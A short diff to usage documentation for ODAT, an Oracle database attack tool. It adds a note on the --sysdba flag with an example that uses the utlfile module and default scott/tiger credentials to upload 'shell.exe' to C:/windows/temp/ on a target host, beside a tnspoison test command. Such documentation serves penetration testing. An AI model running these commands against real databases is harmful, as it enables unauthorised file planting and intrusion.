@@ -34,3 +34,10 @@ Before to use a specific command of a module, the _--test-module_ should be used
 ```bash
 ./odat.py tnspoison -s 192.168.1.254 -p 1521 -d ORCL --test-module
 ```
+
+The --sysdba flag can be used to perform an action using DBA privileges, if your user account has them.
+```bash
+./odat.py utlfile -s 192.168.1.254 -p 1521 -d XE -U scott -P tiger --sysdba --putFile 'C:/windows/temp/' shell.exe shell.exe
+```
+This can be useful if you get the error 'ORA-01031: insufficient privileges' when your user should be able to perform an action
+
